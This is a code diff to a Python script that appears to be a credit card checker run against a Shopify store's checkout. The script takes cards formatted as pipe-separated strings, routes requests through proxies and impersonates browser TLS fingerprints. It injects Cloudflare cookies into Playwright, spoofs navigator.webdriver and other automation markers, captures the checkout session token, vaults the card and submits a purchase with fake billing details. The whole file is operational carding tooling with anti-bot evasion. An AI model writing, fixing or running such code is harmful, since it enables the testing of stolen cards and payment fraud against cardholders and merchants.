@@ -66,7 +66,6 @@ def parse_proxy(proxy_str):
     return None
 
 def parse_proxy_playwright(proxy_str):
-    """Playwright wants {server, username, password} dict."""
     if not proxy_str:
         return None
     parts = proxy_str.strip().split(":", 3)
@@ -116,19 +115,39 @@ def extract_checkout_token(url: str):
     return m.group(1) if m else None
 
 def curl_cookies_to_playwright(curl_cookies) -> list:
-    """Convert curl_cffi cookie jar to Playwright cookie list."""
-    pw_cookies = []
-    for c in curl_cookies:
-        pw_cookies.append({
-            "name":     c.name,
-            "value":    c.value,
-            "domain":   c.domain if c.domain else ".doyoueven.com",
-            "path":     c.path   if c.path   else "/",
-            "httpOnly": False,
-            "secure":   c.secure if hasattr(c, "secure") else True,
-            "sameSite": "Lax",
-        })
-    return pw_cookies
+    """
+    curl_cffi Cookies iterates as (name, value) string pairs.
+    Build Playwright cookie dicts from the underlying jar.
+    """
+    pw = []
+    try:
+        # curl_cffi exposes the underlying requests-compatible jar
+        for cookie in curl_cookies.jar:
+            pw.append({
+                "name":     cookie.name,
+                "value":    cookie.value,
+                "domain":   cookie.domain or ".doyoueven.com",
+                "path":     cookie.path   or "/",
+                "httpOnly": False,
+                "secure":   True,
+                "sameSite": "Lax",
+            })
+    except Exception:
+        # Fallback: iterate as dict items
+        try:
+            for name, value in curl_cookies.items():
+                pw.append({
+                    "name":     name,
+                    "value":    value,
+                    "domain":   ".doyoueven.com",
+                    "path":     "/",
+                    "httpOnly": False,
+                    "secure":   True,
+                    "sameSite": "Lax",
+                })
+        except Exception:
+            pass
+    return pw
 
 async def check_card(cc, proxy_str=None):
     parts = cc.strip().split("|")
@@ -145,9 +164,9 @@ async def check_card(cc, proxy_str=None):
     proxy_url = parse_proxy(proxy_str)
     proxy_pw  = parse_proxy_playwright(proxy_str)
 
-    # ── Phase 1: curl_cffi — TLS-safe, gets Cloudflare cookies + cart ────────
-    curl_jar  = None
-    checkout_url_from_curl = None
+    # ── Phase 1: curl_cffi — TLS fingerprint, seed cookies, add to cart ──────
+    curl_jar             = None
+    checkout_url_final   = None
 
     try:
         async with AsyncSession(
@@ -156,12 +175,10 @@ async def check_card(cc, proxy_str=None):
             timeout=60,
         ) as s:
 
-            # Seed Cloudflare cookies
             r = await s.get(f"{SHOP_BASE}/cart", headers=HEADERS_BASE)
             if r.status_code not in (200, 301, 302):
                 return {"status": "ERROR", "message": f"/cart HTTP {r.status_code}"}
 
-            # Add to cart
             r = await s.post(
                 f"{SHOP_BASE}/cart/add.js",
                 json={"items": [{"id": VARIANT_ID, "quantity": 1}]},
@@ -179,7 +196,8 @@ async def check_card(cc, proxy_str=None):
             if r.status_code not in (200, 201):
                 return {"status": "ERROR", "message": f"Add to cart HTTP {r.status_code}: {r.text[:200]}"}
 
-            # Follow checkout redirect to get the final /checkouts/cn/... URL
+            await asyncio.sleep(1)
+
             r = await s.get(
                 f"{SHOP_BASE}/checkout",
                 headers={
@@ -191,18 +209,15 @@ async def check_card(cc, proxy_str=None):
                 },
                 allow_redirects=True,
             )
-            checkout_url_from_curl = str(r.url)
-
-            # Grab all cookies from curl session
-            curl_jar = s.cookies
+            checkout_url_final = str(r.url)
+            curl_jar           = s.cookies
 
     except Exception as e:
         return {"status": "ERROR", "message": f"curl phase: {str(e)[:300]}"}
 
-    checkout_token = extract_checkout_token(checkout_url_from_curl)
+    checkout_token = extract_checkout_token(checkout_url_final)
 
-    # ── Phase 2: Playwright — load the specific checkout URL with curl cookies ─
-    # Cloudflare cookies are already seeded, so Playwright won't get blocked
+    # ── Phase 2: Playwright — load checkout URL with injected cookies ─────────
     session_token = None
 
     try:
@@ -235,7 +250,6 @@ async def check_card(cc, proxy_str=None):
                 }
             )
 
-            # Mask automation
             await context.add_init_script("""
                 Object.defineProperty(navigator, 'webdriver', { get: () => undefined });
                 Object.defineProperty(navigator, 'plugins',   { get: () => [1, 2, 3] });
@@ -243,15 +257,14 @@ async def check_card(cc, proxy_str=None):
                 window.chrome = { runtime: {} };
             """)
 
-            # Inject curl cookies into Playwright context
-            if curl_jar:
-                pw_cookies = curl_cookies_to_playwright(curl_jar)
-                if pw_cookies:
-                    await context.add_cookies(pw_cookies)
+            # Inject curl cookies
+            pw_cookies = curl_cookies_to_playwright(curl_jar)
+            if pw_cookies:
+                await context.add_cookies(pw_cookies)
 
             page = await context.new_page()
 
-            # Intercept GQL to capture session token in flight
+            # Intercept GQL to capture session token
             async def handle_request(route, req):
                 nonlocal session_token
                 if "unstable/graphql" in req.url and req.method == "POST":
@@ -267,11 +280,11 @@ async def check_card(cc, proxy_str=None):
 
             await page.route("**/*", handle_request)
 
-            # Go directly to the already-resolved checkout URL — no homepage, no /cart
+            # goto the specific checkout URL directly
             for attempt in range(3):
                 try:
                     await page.goto(
-                        checkout_url_from_curl,
+                        checkout_url_final,
                         wait_until="domcontentloaded",
                         timeout=90000,
                     )
@@ -282,16 +295,16 @@ async def check_card(cc, proxy_str=None):
                         return {"status": "ERROR", "message": f"Playwright checkout load failed: {str(e)[:200]}"}
                     await asyncio.sleep(3)
 
-            # Wait for JS to hydrate
             await asyncio.sleep(6)
 
-            # Try DOM extraction
             if not session_token:
                 try:
                     session_token = await page.evaluate("""
                         () => {
                             try {
-                                const all = JSON.stringify(window.__remixContext || window.__checkoutContext || {});
+                                const all = JSON.stringify(
+                                    window.__remixContext || window.__checkoutContext || {}
+                                );
                                 return all.match(/"sessionToken":"([^"]+)"/)?.[1] ?? null;
                             } catch(e) { return null; }
                         }
@@ -299,7 +312,6 @@ async def check_card(cc, proxy_str=None):
                 except:
                     pass
 
-            # Fallback: scan full page HTML
             if not session_token:
                 try:
                     html = await page.content()
@@ -315,16 +327,15 @@ async def check_card(cc, proxy_str=None):
     if not session_token:
         return {"status": "ERROR", "message": "Could not extract session token after JS hydration"}
 
-    # ── Phase 3: curl_cffi — vault + GQL submit (TLS-safe, same cookie jar) ──
+    # ── Phase 3: curl_cffi — vault + GQL submit ───────────────────────────────
     try:
         async with AsyncSession(
             impersonate=IMPERSONATE,
             proxy=proxy_url,
             timeout=60,
-            cookies=curl_jar,           # reuse same session cookies
+            cookies=curl_jar,
         ) as s:
 
-            # Vault card
             vault_r = await s.post(
                 VAULT_URL,
                 json={
@@ -347,7 +358,6 @@ async def check_card(cc, proxy_str=None):
             if not vault_sid:
                 return {"status": "ERROR", "message": f"Card vault failed: {vault_data}"}
 
-            # GQL submit
             billing = {
                 "streetAddress": {
                     "firstName": "John", "lastName": "Doe",
@@ -388,7 +398,7 @@ async def check_card(cc, proxy_str=None):
                     "Content-Type":               "application/json",
                     "X-Shopify-Checkout-Version": "2025-03-18",
                     "Origin":                     SHOP_BASE,
-                    "Referer":                    checkout_url_from_curl,
+                    "Referer":                    checkout_url_final,
                     "Sec-Fetch-Dest":             "empty",
                     "Sec-Fetch-Mode":             "cors",
                     "Sec-Fetch-Site":             "same-origin",
